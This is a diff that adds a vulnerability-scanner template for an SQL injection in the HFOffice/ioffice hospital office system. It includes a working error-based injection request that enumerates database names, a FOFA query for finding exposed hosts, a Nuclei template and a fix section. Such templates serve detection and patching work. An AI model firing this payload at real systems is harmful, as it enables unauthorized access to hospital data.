@@ -1,0 +1,103 @@
+Id:
+VulnIde: 'vuln-Tss-0428-2'
+Name: '红帆-ioffice-SQL注入-list'
+CVEId: ''
+PrivilegeVuln: 0
+Enabled: true
+Level: high
+RequestConfigs:
+  - Method: GET
+    Url: '/api/switch-value/list?sorts=%5B%7B%22Field%22:%22convert(int,stuff((select%20quotename(name)%20from%20sys.databases%20for%20xml%20path(%27%27)),1,0,%27%27))%22%7D%5D&conditions=%5B%5D'
+    Remark: '语料原始请求（已归一化：去掉硬编码主机与浏览器噪声头）'
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -1
+    Target: body
+    Condition: contains_any
+    Content: |-
+      SQL syntax
+      mysql_fetch
+      ORA-01756
+      ORA-00933
+      ORA-00921
+      syntax error at or near
+      Microsoft OLE DB
+      Unclosed quotation mark
+      SQLite3::
+      You have an error in your SQL syntax
+      XPATH syntax error
+      PostgreSQL
+      pg_query()
+      Warning: mysqli
+      System.Data.SqlClient
+TestDepth: single-domain
+Verification: unverified
+Confidence: 60
+Author: TestSecScan
+CweId: 'CWE-89'
+CvssScore: '8.6'
+CvssVector: ""
+AffectedProducts: '语料未标注具体版本（见 References 原链接）'
+Description: |-
+  【语料描述】0x01 产品简介
+
+  红帆HFOffice医微云是广州红帆科技有限公司研发的专注医疗行政办公管理，与企业微信全方位结合，提供协同办公、知识库、专家系统、BI等应用，进一步帮助医院移动办公落地，成就面向医院管理的“智慧管理”。
+
+
+
+
+
+  
+
+  0x02 漏洞概述
+
+  红帆HFOffice list 接口处存在SQL注入漏洞。攻击者可以通过构造恶意的SQL语句，成功注入并执行恶意数据库操作，可能导致敏感信息泄露、数据库被篡改或其他严重后果。
+
+  0x03 网络测绘
+
+
+  body="./config/pc-app-config.js" && title="HFOffice" || app="红帆-ioffice"
+
+  0x04 漏洞复现
+
+
+
+
+
+  
+
+
+  GET /api/switch-value/list?sorts=%5B%7B%22Field%22:%22convert(int,stuff((select%20quotename(name)%20from%20sys.databases%20for%20xml%20path(%27%27)),1,0,%27%27))%22%7D%5D&conditions=%5B%5D HTTP/1.1
+  Host: 
+  User-Agent: Mozilla/5.0 (Windows NT 6.3; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/37.0.2049.0 Safari/537.36
+  Connection: close
+  Accept-Encoding: gz
+
+  0x05 Nuclei
+
+
+  id: HFOffice-api-list-SQLi
+
+  info:
+  name: 红帆-ioffice-list-SQL注入漏洞
+  author: rain
+  severity: high
+  metadata:
+  fofa-query: body="./config/pc-app-config.js" && title="HFOffice" || app="红帆-ioffice"
+
+  http:
+  - raw:
+  - |
+  GET /api/switch-value/list?sorts=%5B%7B%22Field%22:%22convert(int,stuff((select%20quotename(name)%20from%20sys.databases%20for%20xml%20path(%27%27)),1,0,%27%27))%22%7D%5D&conditions=%5B%5D HTTP/1.1
+  Host: {{Hostname}}
+  User-Agent: Mozilla/5.0 (Windows NT 6.3; Win64; x64)
+  【判定依据】注入 payload 使数据库报错，响应体出现数据库报错特征即判定——报错说明注入内容进入了 SQL 语法层且应用未屏蔽错误。
+  【已知边界】应用统一错误页/关闭详细报错时不命中（应改用布尔或时间盲注类模版）；报错特征列表可按目标数据库方言增删。
+  【语料来源】xsssql（xsssql/aid-6391）
+Solution: |-
+  使用参数化查询/预编译语句；关闭数据库详细错误回显，生产环境返回统一错误页。
+AddTime: 2026-09-20T00:00:00+08:00
+References: 'https://github.com/dontian122/POC'
+PocType: yaml
+PocNum: 1
+Hash: ""
